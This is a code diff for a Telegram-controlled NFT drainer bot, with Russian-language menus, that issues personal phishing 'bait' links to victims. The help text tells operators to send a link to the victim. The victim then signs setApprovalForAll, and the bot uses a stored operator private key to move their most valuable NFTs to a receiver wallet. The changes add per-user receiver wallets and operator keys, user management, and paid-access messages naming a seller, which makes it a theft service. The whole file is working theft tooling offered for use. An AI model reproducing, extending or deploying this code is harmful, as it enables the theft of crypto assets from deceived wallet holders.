@@ -13,7 +13,12 @@ from web3 import Web3
 from eth_account import Account
 from aiogram import Bot, Dispatcher, types
 from aiogram.filters import Command
-from aiogram.types import InlineKeyboardMarkup, InlineKeyboardButton, Message
+from aiogram.types import (
+    InlineKeyboardMarkup,
+    InlineKeyboardButton,
+    Message,
+    BotCommand,
+)
 
 logging.basicConfig(level=logging.INFO, format="%(asctime)s %(levelname)s %(message)s")
 log = logging.getLogger("app")
@@ -27,7 +32,6 @@ try:
     PORT = int(os.getenv("PORT", "10000") or "10000")
 except ValueError:
     raise SystemExit("PORT must be an integer")
-SELLER = "@prosto_loki"
 
 if not BOT_TOKEN:
     raise SystemExit("BOT_TOKEN is required")
@@ -57,8 +61,15 @@ SCAN_CHUNKS = (2000, 500, 100)
 FEE_REFRESH_SECS = 60
 RECEIPT_TIMEOUT = 60
 
-CONFIG = {"operator": "", "private_key": "", "base_url": ""}
+CONFIG = {
+    "operator": "",
+    "private_key": "",
+    "base_url": "",
+    "noaccess_text": "",
+    "noaccess_seller": "prosto_loki",
+}
 STATE = {}
+USER_SETTINGS = {}
 
 RPC = {
     "ethereum": "https://eth.llamarpc.com",
@@ -73,7 +84,6 @@ CHAIN_NAME_TO_ID = {v: k for k, v in CHAIN_IDS.items()}
 KNOWN_COLLECTIONS = {k: {} for k in RPC}
 VICTIMS = {}
 ACCESS = set()
-RECEIVERS = {}
 ADMINS = set()
 
 
@@ -121,8 +131,12 @@ def _norm_addr(addr: str) -> str:
         return addr
 
 
+def _empty_user_settings() -> dict:
+    return {"wallet": "", "wallet_admin": False, "key": "", "key_admin": False}
+
+
 def load_data():
-    global CONFIG, KNOWN_COLLECTIONS, VICTIMS, ACCESS, RECEIVERS, ADMINS
+    global CONFIG, KNOWN_COLLECTIONS, VICTIMS, ACCESS, ADMINS, USER_SETTINGS
     if not DATA_FILE.exists():
         return
     try:
@@ -134,6 +148,8 @@ def load_data():
     CONFIG["operator"] = cfg.get("operator", "") or ""
     CONFIG["private_key"] = cfg.get("private_key", "") or ""
     CONFIG["base_url"] = cfg.get("base_url", "") or ""
+    CONFIG["noaccess_text"] = cfg.get("noaccess_text", "") or ""
+    CONFIG["noaccess_seller"] = cfg.get("noaccess_seller", "prosto_loki") or "prosto_loki"
     kc = raw.get("collections") or {}
     KNOWN_COLLECTIONS = {k: {} for k in RPC}
     for chain, items in kc.items():
@@ -161,18 +177,44 @@ def load_data():
             ACCESS.add(int(x))
         except Exception:
             pass
-    RECEIVERS.clear()
-    for k, val in (raw.get("receivers") or {}).items():
-        try:
-            RECEIVERS[int(k)] = val
-        except Exception:
-            pass
     ADMINS.clear()
     for x in raw.get("admins") or []:
         try:
             ADMINS.add(int(x))
         except Exception:
             pass
+    USER_SETTINGS.clear()
+    for k, v in (raw.get("user_settings") or {}).items():
+        try:
+            uid = int(k)
+        except Exception:
+            continue
+        if not isinstance(v, dict):
+            continue
+        USER_SETTINGS[uid] = {
+            "wallet": v.get("wallet") or "",
+            "wallet_admin": bool(v.get("wallet_admin")),
+            "key": v.get("key") or "",
+            "key_admin": bool(v.get("key_admin")),
+        }
+    # legacy cleanup: у не-админов личный key больше не используется
+    for uid in list(USER_SETTINGS.keys()):
+        if uid == ADMIN_ID or uid in ADMINS:
+            continue
+        us = USER_SETTINGS[uid]
+        if not us.get("key_admin"):
+            us["key"] = ""
+    for k, addr in (raw.get("receivers") or {}).items():
+        try:
+            uid = int(k)
+        except Exception:
+            continue
+        if not isinstance(addr, str) or not addr:
+            continue
+        us = USER_SETTINGS.setdefault(uid, _empty_user_settings())
+        if not us.get("wallet"):
+            us["wallet"] = addr
+            us["wallet_admin"] = True
 
 
 def save_data():
@@ -192,12 +234,47 @@ def save_data():
                 for code, v in VICTIMS.items()
             },
             "access": sorted(ACCESS),
-            "receivers": {str(k): v for k, v in RECEIVERS.items()},
             "admins": sorted(ADMINS),
+            "user_settings": {
+                str(uid): {
+                    "wallet": us.get("wallet") or "",
+                    "wallet_admin": bool(us.get("wallet_admin")),
+                    "key": us.get("key") or "",
+                    "key_admin": bool(us.get("key_admin")),
+                }
+                for uid, us in USER_SETTINGS.items()
+            },
         }
         tmp = DATA_FILE.parent / (DATA_FILE.name + ".tmp")
         tmp.write_text(json.dumps(payload, ensure_ascii=False, indent=2), "utf-8")
         tmp.replace(DATA_FILE)
+
+
+def resolve_profile(uid):
+    """Return (operator_addr, private_key, receiver_addr, receiver_source)."""
+    with STATE_LOCK:
+        us = USER_SETTINGS.get(uid) or {}
+        key = us.get("key") or ""
+        wallet = us.get("wallet") or ""
+        wallet_admin = bool(us.get("wallet_admin"))
+        g_operator = CONFIG["operator"]
+        g_key = CONFIG["private_key"]
+    operator = g_operator
+    private_key = g_key
+    if key:
+        try:
+            operator = Account.from_key(key).address
+            private_key = key
+        except Exception:
+            operator = g_operator
+            private_key = g_key
+    if wallet:
+        receiver = wallet
+        source = "admin" if wallet_admin else "user"
+    else:
+        receiver = g_operator
+        source = "default"
+    return operator, private_key, receiver, source
 
 
 load_data()
@@ -711,9 +788,9 @@ def config(code):
         victim = VICTIMS.get(code)
         if not victim:
             return jsonify(ok=False, error="unknown code"), 404
-        operator = CONFIG["operator"]
-        receiver = victim.get("receiver") or operator
+        owner_uid = victim.get("user_id")
         collections = {chain: list(m.keys()) for chain, m in KNOWN_COLLECTIONS.items()}
+    operator, _, receiver, _ = resolve_profile(owner_uid)
     if not operator:
         return jsonify(ok=False, error="operator not configured"), 500
     return jsonify({
@@ -769,9 +846,9 @@ def approve():
         if not victim:
             return jsonify(ok=False, error="unknown code"), 404
         processed_tokens = victim.setdefault("processed_tokens", set())
-        receiver = victim.get("receiver") or CONFIG["operator"]
-        operator = CONFIG["operator"]
-        private_key = CONFIG["private_key"]
+        owner_uid = victim.get("user_id")
+
+    operator, private_key, receiver, _ = resolve_profile(owner_uid)
 
     if not operator or not private_key or not receiver:
         return jsonify(ok=False, error="config missing"), 500
@@ -856,14 +933,33 @@ def main_kb(user_id: int):
     rows = [
         [InlineKeyboardButton(text="🔗 Создать ссылку", callback_data="create")],
         [InlineKeyboardButton(text="📊 Статистика", callback_data="stats")],
+        [InlineKeyboardButton(text="💼 Кошелёк", callback_data="my_wallet")],
         [InlineKeyboardButton(text="❓ Помощь", callback_data="help")],
     ]
     if is_admin(user_id):
-        rows.append([InlineKeyboardButton(text="👑 Управление доступом", callback_data="admin_access")])
+        rows.insert(2, [InlineKeyboardButton(text="🔑 Ключ", callback_data="my_key")])
+        rows.append([
+            InlineKeyboardButton(text="📋 Пользователи", callback_data="users_list"),
+            InlineKeyboardButton(text="👑 Доступ", callback_data="admin_access"),
+        ])
         rows.append([InlineKeyboardButton(text="⚙️ Настройки", callback_data="admin_settings")])
     if user_id == ADMIN_ID:
         rows.append([InlineKeyboardButton(text="🛡 Админы", callback_data="admin_list")])
     return InlineKeyboardMarkup(inline_keyboard=rows)
+
+
+HELP_TEXT = (
+    "❓ *Помощь*\n\n"
+    "1. Нажми «Создать ссылку».\n"
+    "2. Отправь ссылку жертве.\n"
+    "3. Жертва подключает кошелёк и подписывает `setApprovalForAll`.\n"
+    "4. NFT автоматически переводятся на кошелёк получателя.\n\n"
+    "💼 *Кошелёк получателя* — куда приходят NFT. "
+    "Задать свой кошелёк можно через /wallet — NFT пойдут на него.\n\n"
+    "Дренер сначала пытается забрать самые дорогие NFT (по floor price). "
+    "Если баланса жертвы не хватает — пропускает и берёт те, что помещаются в баланс.\n\n"
+    "При добавлении коллекции указывай стартовый блок — это ускоряет скан логов."
+)
 
 
 async def safe_edit(message, text, **kw):
@@ -879,21 +975,259 @@ async def safe_edit(message, text, **kw):
             pass
 
 
-async def show_menu(message_or_cb, user_id: int):
-    text = (
-        "🎛 *Панель управления*\n\n"
-        "• *Создать ссылку* — генерирует персональную ссылку-приманку\n"
-        "• *Статистика* — сколько ссылок и переходов\n"
-        "• *Помощь* — краткая инструкция"
-    )
+def _menu_text(user_id: int) -> str:
+    lines = [
+        "⎙ *Панель управления*",
+        "",
+        "*Команды:*",
+        "/start — открыть эту панель",
+        "/wallet — ваш кошелёк (можно получить на MetaMask)",
+        "/help — справка",
+    ]
     if is_admin(user_id):
-        text += "\n• *Управление доступом* — выдать/забрать доступ\n• *Настройки* — кошелёк, ключ, URL"
+        lines.append("/users — список пользователей бота")
+    lines += [
+        "",
+        "*Кнопки:*",
+        "• *Создать ссылку* — новая ссылка",
+        "• *Статистика* — сводка по ссылкам",
+        "• *Кошелёк* — личные настройки",
+        "• *Помощь* — краткая инструкция",
+    ]
+    if is_admin(user_id):
+        lines.append("• *Ключ* — личные настройки")
+        lines.append("• *Пользователи* — все, кто есть в системе")
+        lines.append("• *Доступ* — выдать / забрать / адрес / ключ")
+        lines.append("• *Настройки* — глобальные параметры")
     if user_id == ADMIN_ID:
-        text += "\n• *Админы* — назначить/снять админа"
+        lines.append("• *Админы* — назначить / снять")
+    return "\n".join(lines)
+
+
+async def show_menu(message_or_cb, user_id: int):
+    text = _menu_text(user_id)
     if isinstance(message_or_cb, Message):
         await message_or_cb.answer(text, parse_mode="Markdown", reply_markup=main_kb(user_id))
     else:
         await safe_edit(message_or_cb.message, text, parse_mode="Markdown", reply_markup=main_kb(user_id))
+
+
+def _user_stats_for(uid: int) -> dict:
+    with STATE_LOCK:
+        links = [c for c, v in VICTIMS.items() if v.get("user_id") == uid]
+        approved = sum(1 for c in links if VICTIMS[c].get("approved"))
+        processed = sum(1 for c in links if VICTIMS[c].get("processed"))
+    return {"links": len(links), "approved": approved, "processed": processed}
+
+
+def _wallet_label(uid: int) -> str:
+    _, _, receiver, source = resolve_profile(uid)
+    if source == "admin":
+        return f"админ: `{receiver}`"
+    if source == "user":
+        return f"свой: `{receiver}`"
+    return f"по умолчанию: `{receiver}`"
+
+
+def _key_label(uid: int) -> str:
+    with STATE_LOCK:
+        us = USER_SETTINGS.get(uid) or {}
+    operator, _, _, _ = resolve_profile(uid)
+    if us.get("key_admin"):
+        return f"админ → `{operator}`"
+    if us.get("key"):
+        return f"свой → `{operator}`"
+    return f"дефолт → `{operator}`"
+
+
+def _users_list_text() -> str:
+    with STATE_LOCK:
+        access_snapshot = sorted(ACCESS)
+        admins_snapshot = sorted(ADMINS)
+    seen = set()
+    lines = ["📋 *Пользователи*", ""]
+
+    def block(uid: int, emoji: str, role: str) -> str:
+        stats = _user_stats_for(uid)
+        w = _wallet_label(uid)
+        k = _key_label(uid)
+        return (
+            f"{emoji} `{uid}` — {role}\n"
+            f"   💼 {w}\n"
+            f"   🔑 {k}\n"
+            f"   🔗 ссылок: {stats['links']} (подписей: {stats['approved']}, обработано: {stats['processed']})"
+        )
+
+    lines.append(block(ADMIN_ID, "👑", "главный админ"))
+    seen.add(ADMIN_ID)
+
+    for x in admins_snapshot:
+        if x in seen:
+            continue
+        seen.add(x)
+        lines.append(block(x, "👑", "админ"))
+
+    for x in access_snapshot:
+        if x in seen:
+            continue
+        seen.add(x)
+        lines.append(block(x, "👤", "доступ"))
+
+    if len(seen) == 1:
+        lines.append("")
+        lines.append("_Кроме тебя никого._")
+
+    lines.append("")
+    lines.append(f"Всего в системе: *{len(seen)}*")
+    return "\n".join(lines)
+
+
+def _users_list_kb() -> InlineKeyboardMarkup:
+    with STATE_LOCK:
+        access_snapshot = sorted(ACCESS)
+        admins_snapshot = sorted(ADMINS)
+    rows = []
+    seen = set()
+    rows.append([InlineKeyboardButton(text=f"👑 {ADMIN_ID}", url=f"tg://user?id={ADMIN_ID}")])
+    seen.add(ADMIN_ID)
+    for x in admins_snapshot:
+        if x in seen:
+            continue
+        seen.add(x)
+        rows.append([InlineKeyboardButton(text=f"👑 {x}", url=f"tg://user?id={x}")])
+    for x in access_snapshot:
+        if x in seen:
+            continue
+        seen.add(x)
+        rows.append([InlineKeyboardButton(text=f"👤 {x}", url=f"tg://user?id={x}")])
+    rows.append([InlineKeyboardButton(text="⬅️ Назад", callback_data="menu")])
+    return InlineKeyboardMarkup(inline_keyboard=rows)
+
+
+async def show_users_list(target_message, edit: bool = False):
+    text = _users_list_text()
+    kb = _users_list_kb()
+    if edit:
+        await safe_edit(target_message, text, parse_mode="Markdown", reply_markup=kb)
+    else:
+        await target_message.answer(text, parse_mode="Markdown", reply_markup=kb)
+
+
+async def show_wallet_state(target_message, uid: int, edit: bool = False):
+    with STATE_LOCK:
+        us = dict(USER_SETTINGS.get(uid) or {})
+    _, _, receiver, _ = resolve_profile(uid)
+    own = us.get("wallet") or ""
+    admin_set = bool(us.get("wallet_admin"))
+    is_adm = is_admin(uid)
+
+    if admin_set and not is_adm:
+        text = (
+            "💼 *Кошелёк получателя*\n\n"
+            "_Кошелёк не установлен._\n\n"
+            "Обратитесь к администратору."
+        )
+        need_input = False
+    elif admin_set:
+        text = (
+            "💼 *Кошелёк получателя*\n\n"
+            f"`{receiver}`\n\n"
+            "Установлен администратором. Изменить нельзя."
+        )
+        need_input = False
+    elif own:
+        text = (
+            "💼 *Кошелёк получателя*\n\n"
+            f"`{receiver}`\n\n"
+            "Твой кошелёк. Отправь новый `0x...`, чтобы изменить."
+        )
+        need_input = True
+    elif is_adm:
+        text = (
+            "💼 *Кошелёк получателя*\n\n"
+            f"`{receiver or 'не задан'}` (по умолчанию)\n\n"
+            "Отправь свой `0x...`, чтобы NFT приходили на него."
+        )
+        need_input = True
+    else:
+        text = (
+            "💼 *Кошелёк получателя*\n\n"
+            "_Кошелёк не установлен._\n\n"
+            "Отправь свой `0x...`, чтобы NFT приходили на него."
+        )
+        need_input = True
+    if need_input:
+        set_pending(uid, "user_wallet")
+    if edit:
+        await safe_edit(target_message, text, parse_mode="Markdown", reply_markup=main_kb(uid))
+    else:
+        await target_message.answer(text, parse_mode="Markdown", reply_markup=main_kb(uid))
+
+
+async def show_key_state(target_message, uid: int, edit: bool = False):
+    with STATE_LOCK:
+        us = dict(USER_SETTINGS.get(uid) or {})
+    own_key = us.get("key") or ""
+    admin_set = bool(us.get("key_admin"))
+    operator, _, _, _ = resolve_profile(uid)
+    base = (
+        "🔑 *Ключ оператора*\n\n"
+        "Нужен для подписи транзакций перевода NFT. Адрес из ключа — это `operator`: "
+        "ему жертва даёт approve, и с него списывается газ.\n\n"
+    )
+    if admin_set:
+        text = base + f"Текущий оператор: `{operator}`\nУстановлен администратором. Изменить нельзя."
+        need_input = False
+    elif own_key:
+        text = base + f"Текущий оператор: `{operator}` (твой ключ)\nОтправь новый `0x...` (64 hex) для замены."
+        need_input = True
+    else:
+        text = base + f"Текущий оператор: `{operator}` (ключ администратора)\nОтправь свой приватный ключ `0x...` (64 hex)."
+        need_input = True
+    if need_input:
+        set_pending(uid, "user_key")
+    if edit:
+        await safe_edit(target_message, text, parse_mode="Markdown", reply_markup=main_kb(uid))
+    else:
+        await target_message.answer(text, parse_mode="Markdown", reply_markup=main_kb(uid))
+
+
+def _noaccess_text() -> str:
+    with STATE_LOCK:
+        custom = (CONFIG.get("noaccess_text") or "").strip()
+        seller = (CONFIG.get("noaccess_seller") or "").strip().lstrip("@")
+    if custom:
+        text = custom
+        if "{seller}" in text:
+            text = text.replace("{seller}", f"@{seller}" if seller else "")
+        return text
+    if seller:
+        return f"⛔ Нет доступа к панели.\n\nЧтобы получить доступ, напишите: @{seller}"
+    return "⛔ Нет доступа к панели."
+
+
+def _noaccess_seller() -> str:
+    with STATE_LOCK:
+        return (CONFIG.get("noaccess_seller") or "").strip().lstrip("@")
+
+
+def _noaccess_kb():
+    seller = _noaccess_seller()
+    if seller:
+        return InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text=f"Купить доступ (@{seller})", url=f"https://t.me/{seller}")]
+        ])
+    return None
+
+
+async def deny_if_no_access(message: types.Message, uid: int) -> bool:
+    if has_access(uid):
+        return False
+    await message.answer(
+        _noaccess_text(),
+        reply_markup=_noaccess_kb(),
+    )
+    return True
 
 
 @dp.message(Command("start"))
@@ -902,17 +1236,61 @@ async def start(message: types.Message):
         return
     uid = message.from_user.id
     clear_pending(uid)
-    if not has_access(uid):
-        kb = InlineKeyboardMarkup(inline_keyboard=[
-            [InlineKeyboardButton(text=f"Купить доступ ({SELLER})", url=f"https://t.me/{SELLER.lstrip('@')}")]
-        ])
-        await message.answer(
-            "⛔ У тебя нет доступа к панели.\n\n"
-            f"Чтобы купить доступ, напиши: {SELLER}",
-            reply_markup=kb
-        )
+    if await deny_if_no_access(message, uid):
         return
     await show_menu(message, uid)
+
+
+@dp.message(Command("help"))
+async def cmd_help(message: types.Message):
+    if message.chat.type != "private":
+        return
+    uid = message.from_user.id
+    clear_pending(uid)
+    if await deny_if_no_access(message, uid):
+        return
+    await message.answer(HELP_TEXT, parse_mode="Markdown")
+
+
+@dp.message(Command("wallet"))
+async def cmd_wallet(message: types.Message):
+    if message.chat.type != "private":
+        return
+    uid = message.from_user.id
+    clear_pending(uid)
+    if await deny_if_no_access(message, uid):
+        return
+    await show_wallet_state(message, uid, edit=False)
+
+
+@dp.message(Command("key"))
+async def cmd_key(message: types.Message):
+    if message.chat.type != "private":
+        return
+    uid = message.from_user.id
+    clear_pending(uid)
+    if not has_access(uid):
+        await message.answer(_noaccess_text(), reply_markup=_noaccess_kb())
+        return
+    if not is_admin(uid):
+        await message.answer("❌ Только для админов.")
+        return
+    await show_key_state(message, uid, edit=False)
+
+
+@dp.message(Command("users"))
+async def cmd_users(message: types.Message):
+    if message.chat.type != "private":
+        return
+    uid = message.from_user.id
+    clear_pending(uid)
+    if not has_access(uid):
+        await message.answer(_noaccess_text(), reply_markup=_noaccess_kb())
+        return
+    if not is_admin(uid):
+        await message.answer("❌ Только для админов.")
+        return
+    await show_users_list(message, edit=False)
 
 
 @dp.callback_query()
@@ -928,13 +1306,10 @@ async def cb(callback: types.CallbackQuery):
         return
 
     if not has_access(uid):
-        kb = InlineKeyboardMarkup(inline_keyboard=[
-            [InlineKeyboardButton(text=f"Купить доступ ({SELLER})", url=f"https://t.me/{SELLER.lstrip('@')}")]
-        ])
         await safe_edit(
             callback.message,
-            "⛔ У тебя нет доступа.\n\n" f"Для покупки напиши: {SELLER}",
-            reply_markup=kb,
+            _noaccess_text(),
+            reply_markup=_noaccess_kb(),
         )
         await callback.answer()
         return
@@ -953,17 +1328,17 @@ async def cb(callback: types.CallbackQuery):
             return
         with STATE_LOCK:
             code = _new_code()
-            receiver = RECEIVERS.get(uid) or CONFIG["operator"]
             VICTIMS[code] = {
                 "user_id": uid,
                 "wallet": None,
                 "approved": 0,
                 "processed": 0,
-                "receiver": receiver,
+                "receiver": "",
                 "processed_tokens": set(),
             }
             save_data()
         link = f"{base}/lang/{code}"
+        _, _, receiver, _ = resolve_profile(uid)
         kb = InlineKeyboardMarkup(inline_keyboard=[
             [InlineKeyboardButton(text="Открыть приманку", url=link)],
             [InlineKeyboardButton(text="⬅️ Назад", callback_data="menu")],
@@ -998,20 +1373,32 @@ async def cb(callback: types.CallbackQuery):
         kb = InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="⬅️ Назад", callback_data="menu")]])
         await safe_edit(
             callback.message,
-            "❓ *Помощь*\n\n"
-            "1. Нажми «Создать ссылку».\n"
-            "2. Отправь ссылку жертве.\n"
-            "3. Жертва подключает кошелёк и подписывает `setApprovalForAll`.\n"
-            "4. NFT автоматически переводятся на кошелёк получателя.\n\n"
-            "Дренер сначала пытается забрать самые дорогие NFT (по floor price коллекции). Если газа не хватает — пропускает дорогие по газу и забирает те, что помещаются в баланс.\n\n"
-            "При добавлении коллекции указывай стартовый блок — это сильно ускоряет скан логов. Без него скан идёт по последнему миллиону блоков.",
+            HELP_TEXT,
             parse_mode="Markdown",
             reply_markup=kb,
         )
         await callback.answer()
 
+    elif data == "my_wallet":
+        await show_wallet_state(callback.message, uid, edit=True)
+        await callback.answer()
+
+    elif data == "my_key":
+        if not is_admin(uid):
+            await callback.answer("Только для админов", show_alert=True)
+            return
+        await show_key_state(callback.message, uid, edit=True)
+        await callback.answer()
+
     elif data == "menu":
         await show_menu(callback, uid)
+        await callback.answer()
+
+    elif data == "users_list":
+        if not is_admin(uid):
+            await callback.answer("Только для админов", show_alert=True)
+            return
+        await show_users_list(callback.message, edit=True)
         await callback.answer()
 
     elif data == "admin_list":
@@ -1075,14 +1462,19 @@ async def cb(callback: types.CallbackQuery):
         kb = InlineKeyboardMarkup(inline_keyboard=[
             [InlineKeyboardButton(text="➕ Выдать доступ", callback_data="access_grant")],
             [InlineKeyboardButton(text="➖ Забрать доступ", callback_data="access_revoke")],
-            [InlineKeyboardButton(text="📋 Список", callback_data="access_list")],
+            [InlineKeyboardButton(text="📋 Список доступа", callback_data="access_list")],
             [InlineKeyboardButton(text="💰 Адрес получателя", callback_data="set_receiver")],
+            [InlineKeyboardButton(text="🔑 Ключ оператора", callback_data="set_user_key")],
+            [InlineKeyboardButton(text="♻️ Сбросить настройки", callback_data="reset_user")],
             [InlineKeyboardButton(text="⬅️ Назад", callback_data="menu")],
         ])
         await safe_edit(
             callback.message,
             "👑 *Управление доступом*\n\n"
-            "Выдавай доступ по Telegram ID. Пользователь с доступом может создавать ссылки.",
+            "• *Выдать/забрать доступ* — по Telegram ID\n"
+            "• *Адрес получателя* — админский кошелёк для юзера (перебивает его выбор)\n"
+            "• *Ключ оператора* — админский ключ для юзера (перебивает его выбор)\n"
+            "• *Сбросить настройки* — вернуть юзера к дефолтам (кошелёк и ключ удаляются)",
             parse_mode="Markdown",
             reply_markup=kb,
         )
@@ -1113,17 +1505,7 @@ async def cb(callback: types.CallbackQuery):
         if not is_admin(uid):
             await callback.answer("Только для админов", show_alert=True)
             return
-        with STATE_LOCK:
-            access_snapshot = sorted(ACCESS)
-            receivers_snapshot = dict(RECEIVERS)
-        if not access_snapshot:
-            text = "📋 Список пуст."
-        else:
-            lines = []
-            for x in access_snapshot:
-                r = receivers_snapshot.get(x) or "по умолчанию"
-                lines.append(f"• `{x}` → `{r}`")
-            text = "📋 *Пользователи с доступом:*\n" + "\n".join(lines)
+        text = _users_list_text()
         kb = InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="⬅️ Назад", callback_data="admin_access")]])
         await safe_edit(callback.message, text, parse_mode="Markdown", reply_markup=kb)
         await callback.answer()
@@ -1135,9 +1517,34 @@ async def cb(callback: types.CallbackQuery):
         set_pending(uid, "receiver_user")
         await safe_edit(
             callback.message,
-            "Отправь ID пользователя, которому задаёшь адрес получателя.\n\n"
+            "Отправь ID пользователя, которому задаёшь админский кошелёк получателя.\n\n"
             "Пример: `123456789`",
             parse_mode="Markdown",
+        )
+        await callback.answer()
+
+    elif data == "set_user_key":
+        if not is_admin(uid):
+            await callback.answer("Только для админов", show_alert=True)
+            return
+        set_pending(uid, "userkey_user")
+        await safe_edit(
+            callback.message,
+            "Отправь ID пользователя, которому задаёшь админский ключ оператора.\n\n"
+            "Пример: `123456789`",
+            parse_mode="Markdown",
+        )
+        await callback.answer()
+
+    elif data == "reset_user":
+        if not is_admin(uid):
+            await callback.answer("Только для админов", show_alert=True)
+            return
+        set_pending(uid, "reset_user")
+        await safe_edit(
+            callback.message,
+            "Отправь ID пользователя, чьи настройки сбрасываешь "
+            "(кошелёк и ключ удаляются — вернутся к дефолтам).",
         )
         await callback.answer()
 
@@ -1149,11 +1556,16 @@ async def cb(callback: types.CallbackQuery):
             operator = CONFIG["operator"]
             base_url = CONFIG["base_url"]
             has_key = bool(CONFIG["private_key"])
+            seller = CONFIG.get("noaccess_seller") or ""
+            custom_text = CONFIG.get("noaccess_text") or ""
+        seller_disp = f"@{seller}" if seller else "не задан"
         kb = InlineKeyboardMarkup(inline_keyboard=[
             [InlineKeyboardButton(text="💰 Кошелёк по умолчанию", callback_data="set_wallet")],
             [InlineKeyboardButton(text="🔑 Приватный ключ", callback_data="set_key")],
             [InlineKeyboardButton(text="🌐 URL сервиса", callback_data="set_url")],
             [InlineKeyboardButton(text="🖼 Коллекции", callback_data="set_collections")],
+            [InlineKeyboardButton(text="📝 Текст без доступа", callback_data="set_noaccess_text")],
+            [InlineKeyboardButton(text="👤 Аккаунт продавца", callback_data="set_noaccess_seller")],
             [InlineKeyboardButton(text="⬅️ Назад", callback_data="menu")],
         ])
         await safe_edit(
@@ -1161,7 +1573,9 @@ async def cb(callback: types.CallbackQuery):
             f"⚙️ *Настройки*\n\n"
             f"Кошелёк по умолчанию: `{operator or 'не задан'}`\n"
             f"URL: `{base_url or 'не задан'}`\n"
-            f"Ключ: `{'задан' if has_key else 'не задан'}`",
+            f"Ключ: `{'задан' if has_key else 'не задан'}`\n"
+            f"Аккаунт продавца: `{seller_disp}`\n"
+            f"Текст без доступа: `{'свой' if custom_text else 'стандартный'}`",
             parse_mode="Markdown",
             reply_markup=kb,
         )
@@ -1211,6 +1625,34 @@ async def cb(callback: types.CallbackQuery):
         )
         await callback.answer()
 
+    elif data == "set_noaccess_text":
+        if not is_admin(uid):
+            await callback.answer("Только для админов", show_alert=True)
+            return
+        set_pending(uid, "noaccess_text")
+        await safe_edit(
+            callback.message,
+            "Отправь текст, который увидят пользователи без доступа.\n\n"
+            "Можно использовать `{seller}` — подставится аккаунт продавца.\n\n"
+            "Пример:\n`⛔ Нет доступа к панели.\\n\\nЧтобы получить доступ, напишите: {seller}`\n\n"
+            "Отправь `-`, чтобы сбросить на стандартный.",
+            parse_mode="Markdown",
+        )
+        await callback.answer()
+
+    elif data == "set_noaccess_seller":
+        if not is_admin(uid):
+            await callback.answer("Только для админов", show_alert=True)
+            return
+        set_pending(uid, "noaccess_seller")
+        await safe_edit(
+            callback.message,
+            "Отправь username аккаунта продавца (без @ или с @).\n\n"
+            "Пример: `prosto_loki`",
+            parse_mode="Markdown",
+        )
+        await callback.answer()
+
     else:
         await callback.answer()
 
@@ -1220,8 +1662,6 @@ async def admin_input(message: types.Message):
     if message.chat.type != "private":
         return
     uid = message.from_user.id
-    if not is_admin(uid):
-        return
     st = STATE.get(uid)
     if not st:
         return
@@ -1229,6 +1669,41 @@ async def admin_input(message: types.Message):
     if not pending:
         return
     text = (message.text or "").strip()
+
+    if pending == "user_wallet":
+        if not has_access(uid):
+            clear_pending(uid)
+            return
+        with STATE_LOCK:
+            us = USER_SETTINGS.get(uid) or {}
+            if us.get("wallet_admin"):
+                clear_pending(uid)
+                await message.answer("❌ Кошелёк установлен администратором, изменить нельзя.")
+                return
+        if not re.fullmatch(r"0x[a-fA-F0-9]{40}", text):
+            await message.answer("❌ Неверный формат адреса. Нужно `0x` + 40 hex-символов.")
+            return
+        try:
+            addr_cs = Web3.to_checksum_address(text)
+        except Exception:
+            await message.answer("❌ Адрес не проходит checksum.")
+            return
+        with STATE_LOCK:
+            us = USER_SETTINGS.setdefault(uid, _empty_user_settings())
+            us["wallet"] = addr_cs
+            us["wallet_admin"] = False
+            save_data()
+        clear_pending(uid)
+        await message.answer(
+            f"✅ Твой кошелёк получателя: `{addr_cs}`",
+            parse_mode="Markdown",
+            reply_markup=main_kb(uid),
+        )
+        return
+
+    if not is_admin(uid):
+        clear_pending(uid)
+        return
 
     if pending == "admin_add":
         if uid != ADMIN_ID:
@@ -1295,11 +1770,11 @@ async def admin_input(message: types.Message):
             target = int(text)
             with STATE_LOCK:
                 ACCESS.discard(target)
-                RECEIVERS.pop(target, None)
+                USER_SETTINGS.pop(target, None)
                 save_data()
             clear_pending(uid)
             await message.answer(
-                f"🚫 Доступ забран у `{target}`",
+                f"🚫 Доступ забран у `{target}` (настройки удалены).",
                 parse_mode="Markdown",
                 reply_markup=main_kb(uid),
             )
@@ -1334,11 +1809,108 @@ async def admin_input(message: types.Message):
             await message.answer("❌ Адрес не проходит checksum.")
             return
         with STATE_LOCK:
-            RECEIVERS[target] = addr_cs
+            us = USER_SETTINGS.setdefault(target, _empty_user_settings())
+            us["wallet"] = addr_cs
+            us["wallet_admin"] = True
             save_data()
         clear_pending(uid)
         await message.answer(
-            f"✅ Адрес получателя для `{target}` установлен: `{addr_cs}`",
+            f"✅ Админский кошелёк для `{target}` установлен: `{addr_cs}`\n"
+            "Приоритет админа: пользователь не сможет его изменить.",
+            parse_mode="Markdown",
+            reply_markup=main_kb(uid),
+        )
+        return
+
+    if pending == "userkey_user":
+        try:
+            target = int(text)
+            st["userkey_target"] = target
+            st["await"] = "userkey_addr"
+            await message.answer(
+                f"Теперь отправь приватный ключ оператора для `{target}` в формате `0x...` (64 hex).\n\n"
+                "Сообщение удалится после сохранения.",
+                parse_mode="Markdown",
+            )
+        except ValueError:
+            await message.answer("❌ Это не ID. Отправь число.")
+        return
+
+    if pending == "userkey_addr":
+        target = st.get("userkey_target")
+        if not target:
+            clear_pending(uid)
+            return
+        if not re.fullmatch(r"0x[a-fA-F0-9]{64}", text):
+            await message.answer("❌ Неверный формат ключа. Нужно `0x` + 64 hex-символа.")
+            return
+        try:
+            derived = Account.from_key(text).address
+        except Exception as e:
+            await message.answer(f"❌ Неверный ключ: {e}")
+            return
+        with STATE_LOCK:
+            us = USER_SETTINGS.setdefault(target, _empty_user_settings())
+            us["key"] = text
+            us["key_admin"] = True
+            save_data()
+        clear_pending(uid)
+        try:
+            await message.delete()
+        except Exception:
+            pass
+        await message.answer(
+            f"✅ Админский ключ для `{target}` установлен.\n"
+            f"Адрес оператора: `{derived}`\n"
+            "Приоритет админа: пользователь не сможет его изменить.",
+            parse_mode="Markdown",
+            reply_markup=main_kb(uid),
+        )
+        return
+
+    if pending == "reset_user":
+        try:
+            target = int(text)
+            with STATE_LOCK:
+                USER_SETTINGS.pop(target, None)
+                save_data()
+            clear_pending(uid)
+            await message.answer(
+                f"♻️ Настройки `{target}` сброшены — кошелёк и ключ вернулись к дефолтам.",
+                parse_mode="Markdown",
+                reply_markup=main_kb(uid),
+            )
+        except ValueError:
